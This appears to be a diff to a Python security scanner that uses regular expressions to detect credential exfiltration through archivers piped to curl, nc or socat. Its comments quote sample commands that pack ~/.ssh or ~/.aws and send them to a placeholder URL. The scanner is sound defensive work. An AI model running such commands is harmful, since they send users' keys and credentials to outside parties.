@@ -84,9 +84,11 @@ _UPLOAD_FLAG = (r'(?<!\S)(?:(?-i:-[a-zA-Z]*[dFT])|--data(?:-binary|-raw|-urlenco
 _INVISIBLE_UNICODE_DESCRIPTION = "invisible or bidirectional Unicode control character (possible obfuscation)"
 # What a pipe can carry off: those files, or a key folder an archiver packs (`tar cz ~/.ssh | curl -T - URL`). A folder
 # any other program names is not sent (`docker run -v ~/.aws:/root/.aws ... | curl -d @- URL`).
-_ARCHIVER_RE = r'\b(?:(?:bsd)?tar|zip|7z)\b'
-_SECRET_PIPE_SOURCE = (rf'(?:{_SECRET_FILE_ANYWHERE}|{_ARCHIVER_RE}(?:(?!{_ARCHIVER_RE})[^|;&\n])*?'
-                       rf'{_HOME_PREFIX}\.(?:ssh|aws|gnupg)(?![\w.-]))')
+# The archiver is a program word (`site.tar.gz` is none), and the first folder after it decides: retrying from every
+# later one makes a long file list quadratic.
+_ARCHIVER_RE = r'(?<![\w.-])(?:(?:bsd)?tar|zip|7z)(?:\.exe)?(?=\s)'
+_SECRET_PIPE_SOURCE = (rf'(?:{_SECRET_FILE_ANYWHERE}|(?>{_ARCHIVER_RE}(?:(?!{_ARCHIVER_RE})[^|;&\n])*?'
+                       rf'{_HOME_PREFIX}\.(?:ssh|aws|gnupg)(?![\w.-])))')
 _NETCAT_RE = r'(?:nc|ncat|netcat|socat)(?:\.\w+)?(?=[\s<>]|&>)'
 _CREDENTIAL_NETCAT_DESCRIPTION = "send a credential file through nc/socat (possible exfiltration)"
 _CREDENTIAL_UPLOAD_DESCRIPTION = "upload a secret or credential file via curl/wget (possible exfiltration)"
